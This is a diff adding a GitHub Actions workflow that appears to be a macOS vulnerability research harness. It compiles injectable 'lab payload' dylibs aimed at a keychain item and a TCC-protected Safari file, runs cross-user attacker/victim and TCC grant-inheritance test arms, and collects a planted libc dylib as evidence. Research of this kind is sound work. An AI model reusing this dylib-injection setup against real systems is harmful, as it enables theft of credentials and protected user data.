@@ -1,0 +1,108 @@
+name: p019-r3
+
+"on":
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+concurrency:
+  group: p019-r3-${{ github.ref }}
+  cancel-in-progress: false
+
+jobs:
+  p019:
+    runs-on: macos-latest
+    timeout-minutes: 45
+    env:
+      P019_WORK: ${{ runner.temp }}/p019
+      P019_DL: ${{ runner.temp }}/dl
+      P019_REPO: ${{ github.workspace }}
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: preflight
+        shell: bash
+        run: |
+          set -ux
+          uname -a
+          sw_vers
+          id
+          csrutil status || true
+          ls -ld /Users/Shared || true
+          dotnet --list-sdks || true
+          dotnet --list-runtimes || true
+
+      - name: served sdk 11.0.101
+        shell: bash
+        run: |
+          set -ux
+          mkdir -p "$RUNNER_TEMP/sdk"
+          curl -sSL https://dot.net/v1/dotnet-install.sh -o "$RUNNER_TEMP/di.sh"
+          bash "$RUNNER_TEMP/di.sh" --version 11.0.101 --install-dir "$RUNNER_TEMP/sdk" || true
+          if [ -x "$RUNNER_TEMP/sdk/dotnet" ]; then echo "$RUNNER_TEMP/sdk" > "$RUNNER_TEMP/sdkpath"; else echo "$HOME/.dotnet" > "$RUNNER_TEMP/sdkpath"; fi
+          echo "SDK=$(cat "$RUNNER_TEMP/sdkpath")"
+          "$(cat "$RUNNER_TEMP/sdkpath")/dotnet" --list-sdks || true
+          "$(cat "$RUNNER_TEMP/sdkpath")/dotnet" --list-runtimes || true
+
+      - name: official pwsh 7.7.1 tarball
+        shell: bash
+        run: |
+          set -eux
+          mkdir -p "$RUNNER_TEMP/dl"
+          curl -fsSL -o "$RUNNER_TEMP/dl/pwsh.tar.gz" https://github.com/PowerShell/PowerShell/releases/download/v7.7.1/powershell-7.7.1-osx-arm64.tar.gz
+          echo "3f52dfa9246041c054f5014f43662e0823c25ad4a0e61401c878ad15b7863e27  $RUNNER_TEMP/dl/pwsh.tar.gz" | shasum -a 256 -c -
+          mkdir -p "$RUNNER_TEMP/dl/x"; tar xzf "$RUNNER_TEMP/dl/pwsh.tar.gz" -C "$RUNNER_TEMP/dl/x"
+          shasum -a 256 "$RUNNER_TEMP/dl/x/pwsh"
+          codesign -dvvv "$RUNNER_TEMP/dl/x/pwsh" 2>&1 | grep -E 'Identifier=|TeamIdentifier=|CDHash=|flags=' || true
+
+      - name: build lab payloads
+        shell: bash
+        run: |
+          set -eux
+          mkdir -p "$RUNNER_TEMP/p019"
+          clang -dynamiclib -O2 \
+            -DU019_DEFAULT_CANARY='"/Users/Shared/p019/exfil-victim.txt"' \
+            -DU019_DEFAULT_KC='"/Users/runner/p019.kc"' \
+            -DU019_DEFAULT_SVC='"p019-cross"' -DU019_DEFAULT_ACCT='"p019"' \
+            -o "$RUNNER_TEMP/p019/payload.dylib" p019-r3/payload-r3.c \
+            -Wl,-reexport_library,/usr/lib/libSystem.B.dylib -framework Security -framework CoreFoundation
+          codesign -f -s - "$RUNNER_TEMP/p019/payload.dylib"
+          clang -dynamiclib -O2 \
+            -DU019_DEFAULT_CANARY='"/Users/Shared/p019/exfil-tcc.txt"' \
+            -DU019_DEFAULT_TCC_READ='"/Users/runner/Library/Safari/p019-tcc-secret.txt"' \
+            -o "$RUNNER_TEMP/p019/payload-tcc.dylib" p019-r3/payload-r3.c \
+            -Wl,-reexport_library,/usr/lib/libSystem.B.dylib -framework Security -framework CoreFoundation
+          codesign -f -s - "$RUNNER_TEMP/p019/payload-tcc.dylib"
+          clang -O2 -o "$RUNNER_TEMP/p019/reader" p019-r3/reader.c -framework Security -framework CoreFoundation
+          codesign -f -s - -i lab.p019.reader "$RUNNER_TEMP/p019/reader"
+
+      - name: cross-user arm (uid 501 victim, uid 502 attacker, root lab arm)
+        shell: bash
+        run: bash p019-r3/cross.sh
+
+      - name: tcc arm (grant-inheritance; best effort)
+        shell: bash
+        continue-on-error: true
+        run: |
+          SDK="$(cat "$RUNNER_TEMP/sdkpath")"
+          echo "tcc sdk=$SDK"
+          P019_SDK="$SDK" bash p019-r3/tcc-arm.sh
+
+      - name: collect evidence
+        if: always()
+        shell: bash
+        run: |
+          mkdir -p "$RUNNER_TEMP/p019-evidence"
+          cp -R /Users/Shared/p019/. "$RUNNER_TEMP/p019-evidence/" 2>/dev/null || true
+          cp /Users/Shared/p019-tools/libc.dylib "$RUNNER_TEMP/p019-evidence/planted-libc.dylib" 2>/dev/null || true
+          cp /tmp/p019-*.out "$RUNNER_TEMP/p019-evidence/" 2>/dev/null || true
+          ls -la "$RUNNER_TEMP/p019-evidence" || true
+          echo "=== cross log tail"; tail -60 /Users/Shared/p019/log.txt 2>/dev/null || true
+          echo "=== tcc log tail"; tail -40 /Users/Shared/p019/tcc.log 2>/dev/null || true
+
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: p019-r3-evidence
+          path: ${{ runner.temp }}/p019-evidence
